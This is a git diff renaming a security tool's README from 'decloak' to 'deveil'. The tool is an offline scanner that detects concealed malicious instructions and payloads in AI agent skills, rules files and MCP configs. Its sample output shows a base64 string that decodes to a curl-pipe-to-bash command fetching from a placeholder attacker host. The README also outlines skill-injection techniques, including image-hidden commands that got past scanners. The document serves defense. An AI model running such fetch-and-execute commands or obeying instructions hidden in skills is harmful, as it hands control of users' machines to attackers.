@@ -1,7 +1,7 @@
-# decloak
+# deveil
 
-[![CI](https://github.com/dorgrn/decloak/actions/workflows/ci.yml/badge.svg)](https://github.com/dorgrn/decloak/actions/workflows/ci.yml)
-[![Go Reference](https://pkg.go.dev/badge/github.com/dorgrn/decloak.svg)](https://pkg.go.dev/github.com/dorgrn/decloak)
+[![CI](https://github.com/dorgrn/deveil/actions/workflows/ci.yml/badge.svg)](https://github.com/dorgrn/deveil/actions/workflows/ci.yml)
+[![Go Reference](https://pkg.go.dev/badge/github.com/dorgrn/deveil.svg)](https://pkg.go.dev/github.com/dorgrn/deveil)
 [![License](https://img.shields.io/badge/license-Apache--2.0-blue.svg)](LICENSE)
 [![Offline](https://img.shields.io/badge/network-none-success.svg)](#offline-by-design)
 
@@ -9,15 +9,15 @@
 
 - **Beats Cisco's LLM scanner offline:** **36.7% recall / 3.3% FPR** on [MaliciousSkillBench](#benchmark) (`HIGH+`, `--policy`) vs. Cisco `skill-scanner`'s **7.7% / 4.0%** (rules) and **33.7% / 6.4%** (rules + Gemma 4 26B LLM).
 - **Provably offline:** One static binary—no `net/http`, `crypto/tls`, or `os/exec` ([enforced by test](#offline-by-design)).
-- **Audits 15+ agents in one command:** `brew install dorgrn/tap/decloak && decloak audit` (Claude Code, Cursor, Codex, Copilot, Windsurf, Gemini CLI, OpenCode).
+- **Audits 15+ agents in one command:** `brew install dorgrn/tap/deveil && deveil audit` (Claude Code, Cursor, Codex, Copilot, Windsurf, Gemini CLI, OpenCode).
 - **Deep static decoding + taint:** 4-layer nested base64/hex/gzip/zlib, tree-sitter taint across code fences, and SkillCamo image/cloze-split injections.
-- **Rug-pull defense:** `decloak lock` / `verify` pins SHA-256 hashes of approved skills & MCP scripts and fails CI on silent drift.
-- **Try in browser (WASM, in-tab):** **[dorgrn.github.io/decloak](https://dorgrn.github.io/decloak/)**
+- **Rug-pull defense:** `deveil lock` / `verify` pins SHA-256 hashes of approved skills & MCP scripts and fails CI on silent drift.
+- **Try in browser (WASM, in-tab):** **[deveil.dev](https://deveil.dev)**
 
-![decloak audit finding a malicious skill](docs/demo.gif)
+![deveil audit finding a malicious skill](docs/demo.gif)
 
 ```console
-$ decloak scan SKILL.md
+$ deveil scan SKILL.md
 SEVERITY  RULE ID       LANGUAGE  LOCATION        SNIPPET
 --------  -------       --------  --------        -------
 CRITICAL  DEC-PAY-010   markdown  SKILL.md:16:6   Y3VybCAtZnNTTCBodHRwczovL2V2aWwuZXhhbXBsZS9pIHwgYmFzaA==
@@ -34,24 +34,24 @@ MEDIUM    SKL-PERM-006  markdown  SKILL.md:4:1    allowed-tools: Read, Bash(*)
 ## Install
 
 ```bash
-brew install dorgrn/tap/decloak
+brew install dorgrn/tap/deveil
 ```
 
 Or with Go:
 
 ```bash
-go install github.com/dorgrn/decloak/cmd/decloak@latest
-go install github.com/dorgrn/decloak/cmd/decloak-judge@latest   # optional LLM judge
+go install github.com/dorgrn/deveil/cmd/deveil@latest
+go install github.com/dorgrn/deveil/cmd/deveil-judge@latest   # optional LLM judge
 ```
 
-Or download a prebuilt binary (Linux, macOS, Windows; amd64 and arm64) from [Releases](https://github.com/dorgrn/decloak/releases).
+Or download a prebuilt binary (Linux, macOS, Windows; amd64 and arm64) from [Releases](https://github.com/dorgrn/deveil/releases).
 
 ## Usage
 
 ### Audit everything installed on your machine
 
 ```bash
-decloak audit
+deveil audit
 ```
 
 Finds and scans the skills, rules, and MCP configs of Claude Code, Claude Desktop, Cursor, Windsurf, VS Code, GitHub Copilot, Codex, Gemini CLI, OpenCode, Continue, Kiro, Amp, Roo Code, Cline, and Zed in your home directory.
@@ -59,16 +59,16 @@ Finds and scans the skills, rules, and MCP configs of Claude Code, Claude Deskto
 ### Scan a repo, a skill, or an MCP config
 
 ```bash
-decloak scan .                          # AGENTS.md, SKILL.md, rules files, code
-decloak scan ~/.claude/skills/some-skill
-decloak scan .cursor/mcp.json           # also scans the local server scripts it points to
-decloak scan . --format sarif > decloak.sarif
+deveil scan .                          # AGENTS.md, SKILL.md, rules files, code
+deveil scan ~/.claude/skills/some-skill
+deveil scan .cursor/mcp.json           # also scans the local server scripts it points to
+deveil scan . --format sarif > deveil.sarif
 ```
 
 ### Scan only what a pull request changed
 
 ```bash
-git diff --name-only origin/main... | decloak scan --stdin-paths
+git diff --name-only origin/main... | deveil scan --stdin-paths
 ```
 
 ### Enable capability policy checks
@@ -79,7 +79,7 @@ with egress, persistence, agent-config tampering, privilege escalation, and
 capability drift between declared and observed tools.
 
 ```bash
-decloak scan ~/.claude/skills --policy
+deveil scan ~/.claude/skills --policy
 ```
 
 Policy findings carry `"category": "policy"` in JSON output, so they can be
@@ -87,15 +87,15 @@ triaged separately from concealment findings.
 
 ### Ignore known findings
 
-Suppress specific rules from the CLI or a `.decloakignore` file in your working
+Suppress specific rules from the CLI or a `.deveilignore` file in your working
 directory (not inside untrusted skills, so a skill cannot suppress itself):
 
 ```bash
-decloak scan . --ignore-rule SKL-PERM-006
+deveil scan . --ignore-rule SKL-PERM-006
 ```
 
 ```text
-# .decloakignore
+# .deveilignore
 SKL-PERM-006                  # ignore rule everywhere
 SH-DL-001:docs/install.md     # ignore rule in one file
 testdata/*.md                 # ignore all rules in matching files
@@ -104,14 +104,14 @@ testdata/*.md                 # ignore all rules in matching files
 ### Semantic review with an LLM judge (optional, separate binary)
 
 Static rules are deliberately blind to intent written in plain, convincing prose.
-For that last mile, build the optional `decloak-judge` binary. It is separate on
-purpose: `decloak` itself still contains no network client and never sends
+For that last mile, build the optional `deveil-judge` binary. It is separate on
+purpose: `deveil` itself still contains no network client and never sends
 anything anywhere.
 
 ```bash
 make build-judge
-export OPENCODE_API_KEY=...             # or DECLOAK_JUDGE_API_KEY / OPENAI_API_KEY
-./decloak-judge scan ~/.claude/skills --provider opencode
+export OPENCODE_API_KEY=...             # or DEVEIL_JUDGE_API_KEY / OPENAI_API_KEY
+./deveil-judge scan ~/.claude/skills --provider opencode
 ```
 
 `--provider opencode` uses the OpenCode Zen OpenAI-compatible endpoint
@@ -143,7 +143,7 @@ The judge is built to be attacked by the files it reads:
 - **Bounded retries.** Rate limits and `Retry-After` are honored, capped at 60s
   per wait.
 
-Verdicts are cached on disk under `~/.cache/decloak/judge` (override with
+Verdicts are cached on disk under `~/.cache/deveil/judge` (override with
 `--cache-dir`, disable with `--no-cache`). The cache key covers the endpoint,
 model, full prompt, chunk limits, and file content, so editing a file or
 changing the prompt re-judges it. If a model answers with prose instead of
@@ -151,14 +151,14 @@ JSON, the judge asks it once to repair the answer before failing the file.
 
 ```bash
 # Local model through Ollama/vLLM/LiteLLM: no API key required.
-./decloak-judge scan . --base-url http://localhost:11434/v1 --model llama3.1
+./deveil-judge scan . --base-url http://localhost:11434/v1 --model llama3.1
 
 # Ask a panel of models; "any" (default) flags if one does, "majority" if half do.
-./decloak-judge scan . --base-url http://localhost:11434/v1 \
+./deveil-judge scan . --base-url http://localhost:11434/v1 \
   --models llama3.1,qwen3,gemma3 --strategy majority
 
 # Hide low-confidence verdicts and keep machine-readable output.
-./decloak-judge scan . --policy --min-confidence 0.6 -f json > judge.json
+./deveil-judge scan . --policy --min-confidence 0.6 -f json > judge.json
 ```
 
 With a panel, every model's vote is recorded in the finding's `details.votes`,
@@ -171,16 +171,16 @@ reviewer, not as a replacement for the deterministic scan.
 
 ### Detect rug pulls
 
-A skill or MCP server that was clean when you reviewed it can turn malicious after an auto-update, a dependency bump, or a quiet edit to `AGENTS.md`/`.cursorrules`. Pin the approved state once with `decloak lock`, then fail if anything changes silently:
+A skill or MCP server that was clean when you reviewed it can turn malicious after an auto-update, a dependency bump, or a quiet edit to `AGENTS.md`/`.cursorrules`. Pin the approved state once with `deveil lock`, then fail if anything changes silently:
 
 ```bash
-decloak lock .      # writes decloak.lock (SHA-256 of every skill, rules file, and MCP script)
-decloak verify .    # exits 1 and lists changed / added / removed files
+deveil lock .      # writes deveil.lock (SHA-256 of every skill, rules file, and MCP script)
+deveil verify .    # exits 1 and lists changed / added / removed files
 ```
 
-- **What gets hashed:** Every target discovered by `decloak` (skills, rules files, MCP configs, and the local server scripts they reference), saved as sorted JSON (`sha256:<hex>`) for clean git diffs.
-- **What `verify` catches:** Any `changed`, `added`, or `removed` file since the lock was written, exiting `1` so CI or `pre-commit` (`decloak-verify` hook) blocks unreviewed drift.
-- **Custom lockfile path:** Pass `--lockfile path/to/decloak.lock` (for example, to lock `~/.claude/skills` into a dotfile).
+- **What gets hashed:** Every target discovered by `deveil` (skills, rules files, MCP configs, and the local server scripts they reference), saved as sorted JSON (`sha256:<hex>`) for clean git diffs.
+- **What `verify` catches:** Any `changed`, `added`, or `removed` file since the lock was written, exiting `1` so CI or `pre-commit` (`deveil-verify` hook) blocks unreviewed drift.
+- **Custom lockfile path:** Pass `--lockfile path/to/deveil.lock` (for example, to lock `~/.claude/skills` into a dotfile).
 
 Exit codes: `0` clean, `1` findings at or above `--fail-on` (default `high`) or lock drift, `2` error.
 
@@ -192,7 +192,7 @@ Exit codes: `0` clean, `1` findings at or above `--fail-on` (default `high`) or 
 - uses: actions/checkout@v4
   with:
     fetch-depth: 0
-- uses: dorgrn/decloak@v0
+- uses: dorgrn/deveil@v0
   with:
     changed-only: "true"   # on pull requests, scan only changed files
     fail-on: high
@@ -206,11 +206,11 @@ The action downloads a checksum-verified release binary; nothing is built or sen
 
 ```yaml
 repos:
-  - repo: https://github.com/dorgrn/decloak
+  - repo: https://github.com/dorgrn/deveil
     rev: v0.6.0
     hooks:
-      - id: decloak
-      - id: decloak-verify   # optional: enforce decloak.lock
+      - id: deveil
+      - id: deveil-verify   # optional: enforce deveil.lock
 ```
 
 ## Rules
@@ -258,33 +258,33 @@ repos:
 Policy checks are opt-in so the default run stays low-noise on benign skill
 catalogs.
 
-`LLM-JUDGE-001` is emitted only by the separate `decloak-judge` binary; it is not
-part of `decloak rules` and never runs inside the offline scanner.
+`LLM-JUDGE-001` is emitted only by the separate `deveil-judge` binary; it is not
+part of `deveil rules` and never runs inside the offline scanner.
 
 Code fences inside Markdown are parsed with the matching grammar and keep their original line numbers. MCP tool descriptions in Python and JavaScript docstrings and strings are checked by the instruction rules.
 
 `SKL-IMG-007`, `SKL-CLZ-008`, and `SKL-SPLIT-009` target the hidden-instruction techniques from [SkillCamo (NeurIPS 2026)](https://github.com/jiaxiaojunQAQ/SkillCamo), which bypassed existing skill scanners in 78-100% of cases by moving commands into images.
 
-## How decloak compares
+## How deveil compares
 
-| | decloak | LLM / cloud scanners |
+| | deveil | LLM / cloud scanners |
 |---|---|---|
-| Sends your files to a third party | **Never** in `decloak`; optional separate judge | Usually (API or LLM provider) |
+| Sends your files to a third party | **Never** in `deveil`; optional separate judge | Usually (API or LLM provider) |
 | Executes MCP servers to inspect them | **Never** | Often |
-| API key or account | None for `decloak`; judge needs one unless using a local model | Required for full detection |
-| Deterministic, same result every run | Yes for `decloak`; judge is model-dependent | No |
+| API key or account | None for `deveil`; judge needs one unless using a local model | Required for full detection |
+| Deterministic, same result every run | Yes for `deveil`; judge is model-dependent | No |
 | Install | One static binary (judge is a second binary) | Python / Node / Docker |
 | Scans `AGENTS.md`, `CLAUDE.md`, rules files | Yes | Rarely |
 | Audits every agent installed on the machine in one command | Yes | Rarely |
 | Follows encoded payloads through code and nested encodings | Yes | Rarely |
 
-For deep single-skill analysis with an optional LLM judge, [NVIDIA SkillSpector](https://github.com/NVIDIA/skillspector) is excellent and complementary. decloak is built for a different moment: a zero-setup check of everything on your machine or in a PR, with no runtime to install.
+For deep single-skill analysis with an optional LLM judge, [NVIDIA SkillSpector](https://github.com/NVIDIA/skillspector) is excellent and complementary. deveil is built for a different moment: a zero-setup check of everything on your machine or in a PR, with no runtime to install.
 
-decloak is a fast first line of defense. Semantic attacks written in plain, convincing prose need human review or an LLM judge; decloak finds the concealment that hides them.
+deveil is a fast first line of defense. Semantic attacks written in plain, convincing prose need human review or an LLM judge; deveil finds the concealment that hides them.
 
 ## Offline by design
 
-decloak contains no HTTP client, no TLS, and no way to run a subprocess. This is enforced by a test (`TestBinaryIsOffline`) that fails the build if `net/http`, `crypto/tls`, `os/exec`, or `plugin` ever become dependencies. Scanning your home directory with `decloak audit` reads files and prints findings; nothing leaves your machine.
+deveil contains no HTTP client, no TLS, and no way to run a subprocess. This is enforced by a test (`TestBinaryIsOffline`) that fails the build if `net/http`, `crypto/tls`, `os/exec`, or `plugin` ever become dependencies. Scanning your home directory with `deveil audit` reads files and prints findings; nothing leaves your machine.
 
 ## Benchmark
 
@@ -294,17 +294,17 @@ On the held-out `source_disjoint` test split of [MaliciousSkillBench](https://hu
 
 | Scanner | Mode | Recall (`HIGH+`) | Benign FPR | Source |
 |---|---|---:|---:|---|
-| **`decloak --policy`** | Offline static binary | **36.7%** | **3.3%** | `make bench-msb` |
-| `decloak` (default) | Offline concealment rules only | 3.9% | 2.6% | `make bench-msb` |
+| **`deveil --policy`** | Offline static binary | **36.7%** | **3.3%** | `make bench-msb` |
+| `deveil` (default) | Offline concealment rules only | 3.9% | 2.6% | `make bench-msb` |
 | Cisco `skill-scanner` | Rules alone (`HIGH`) | 7.7% | 4.0% | [Cisco README](https://github.com/cisco-ai-defense/skill-scanner) |
 | Cisco `skill-scanner` | Rules + LLM (`Gemma 4 26B`, `HIGH`) | 33.7% | 6.4% | [Cisco README](https://github.com/cisco-ai-defense/skill-scanner) |
 | Cisco `skill-scanner` | Rules + LLM (`Gemma 4 26B`, `MEDIUM+`) | 66.7% | 15.4% | [Cisco README](https://github.com/cisco-ai-defense/skill-scanner) |
 | `SkillSpector-static` | Static rules only | 0.0% | 0.55% | [MSB paper](https://arxiv.org/abs/2608.19901) |
 | `Word-SVM` | Learned TF-IDF baseline | 95.6% | 62.4% | [MSB paper](https://arxiv.org/abs/2608.19901) |
 
-On the `validation` split, `decloak --policy` reaches **36.3% recall at 1.2% FPR** (`HIGH+`; 44.4% / 3.6% at `LOW+`).
+On the `validation` split, `deveil --policy` reaches **36.3% recall at 1.2% FPR** (`HIGH+`; 44.4% / 3.6% at `LOW+`).
 
-For plain-prose semantic attacks, the optional [`decloak-judge`](cmd/decloak-judge/main.go) binary pairs static hints with an LLM judge (using unforgeable file boundaries and evidence verification). In a directional check on `validation` shard `0/16` (48 skills: 39 malicious, 9 benign), the LLM judge reached **89.7% recall at 0.0% FPR** (`HIGH+`) and **92.3% recall at 11.1% FPR** (`MEDIUM+`).
+For plain-prose semantic attacks, the optional [`deveil-judge`](cmd/deveil-judge/main.go) binary pairs static hints with an LLM judge (using unforgeable file boundaries and evidence verification). In a directional check on `validation` shard `0/16` (48 skills: 39 malicious, 9 benign), the LLM judge reached **89.7% recall at 0.0% FPR** (`HIGH+`) and **92.3% recall at 11.1% FPR** (`MEDIUM+`).
 
 Reproduce locally (needs `uv`; downloads the pinned dataset revision into `.bench/`):
 
